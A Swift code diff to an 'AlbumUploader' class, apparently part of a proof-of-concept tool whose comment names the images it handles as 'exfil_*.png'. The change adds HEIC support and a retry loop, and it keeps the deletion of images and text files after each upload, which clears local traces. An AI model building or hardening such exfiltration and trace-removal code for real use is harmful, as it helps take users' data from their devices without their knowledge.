@@ -59,7 +59,7 @@ final class AlbumUploader {
 
         // 图片文件（POC 生成的是 exfil_*.png）
         let images = files
-            .filter { ["png", "jpg", "jpeg"].contains($0.pathExtension.lowercased()) }
+            .filter { ["png", "jpg", "jpeg", "heic", "heif"].contains($0.pathExtension.lowercased()) }
             .sorted { $0.lastPathComponent < $1.lastPathComponent }
 
         if images.isEmpty { return 0 }
@@ -72,9 +72,20 @@ final class AlbumUploader {
                 ? ((try? String(contentsOf: textURL, encoding: .utf8)) ?? "")
                 : ""
 
+            var uploaded = false
+            for attempt in 1...3 {
+                do {
+                    try uploadOne(imageURL: imageURL, textURL: textURL, text: text)
+                    uploaded = true
+                    log("album-up: ok \(imageURL.lastPathComponent) attempt=\(attempt)")
+                    break
+                } catch {
+                    log("album-up: fail \(imageURL.lastPathComponent) attempt=\(attempt) err=\(error)")
+                    Thread.sleep(forTimeInterval: 0.6)
+                }
+            }
             do {
-                try uploadOne(imageURL: imageURL, textURL: textURL, text: text)
-                // 成功 → 删除图片与文本
+                guard uploaded else { continue }
                 try? fm.removeItem(at: imageURL)
                 if fm.fileExists(atPath: textURL.path) {
                     try? fm.removeItem(at: textURL)
